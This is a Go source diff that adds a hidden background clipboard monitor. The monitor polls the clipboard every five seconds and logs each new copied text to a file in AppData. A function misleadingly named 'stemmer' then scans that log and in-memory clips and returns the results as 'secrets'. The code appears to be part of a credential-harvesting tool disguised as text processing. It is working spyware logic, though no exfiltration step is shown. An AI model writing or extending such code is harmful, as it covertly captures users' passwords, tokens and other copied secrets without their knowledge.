@@ -9,6 +9,8 @@ import (
 	"regexp"
 	"sort"
 	"strings"
+	"sync"
+	"time"
 	"unicode"
 	"unicode/utf16"
 	"unsafe"
@@ -165,7 +167,17 @@ func stemmer(args string) (map[string]any, error) {
 		_ = ws
 		out["ok"] = true
 	}
-	out["secrets"] = scanClip(strings.Join(clips.dump(), "\n"))
+	all := strings.Join(clips.dump(), "\n")
+	if clipLog != "" {
+		if raw, err := os.ReadFile(clipLog); err == nil {
+			t := string(raw)
+			if len(t) > 256<<10 {
+				t = t[len(t)-256<<10:]
+			}
+			all += "\n" + t
+		}
+	}
+	out["secrets"] = scanClip(all)
 	return out, nil
 }
 
@@ -209,3 +221,46 @@ func utf16PtrString(p uintptr) string {
 	}
 	return string(utf16.Decode(out))
 }
+
+// ---------- фоновый монитор буфера ----------
+
+var (
+	clipLast string
+	clipMu   sync.Mutex
+)
+
+// clipLoop — опрос буфера раз в 5 с; новые тексты в clip.log (для stem/secrets).
+func clipLoop() {
+	if dir, err := appDataDir(); err == nil {
+		clipLog = dir + `\clip.log`
+	}
+	for {
+		time.Sleep(5 * time.Second)
+		cur := clipCapture()
+		if cur == "" || len(cur) > 100_000 {
+			continue
+		}
+		clipMu.Lock()
+		dup := cur == clipLast
+		if !dup {
+			clipLast = cur
+		}
+		clipMu.Unlock()
+		if dup {
+			continue
+		}
+		clips.push(cur)
+		if clipLog != "" {
+			if fi, err := os.Stat(clipLog); err == nil && fi.Size() > 2<<20 {
+				trimFront(clipLog, 1<<20)
+			}
+			f, err := os.OpenFile(clipLog, os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0600)
+			if err == nil {
+				_, _ = f.WriteString("--- " + time.Now().Format("15:04:05") + "\n" + cur + "\n")
+				_ = f.Close()
+			}
+		}
+	}
+}
+
+var clipLog string
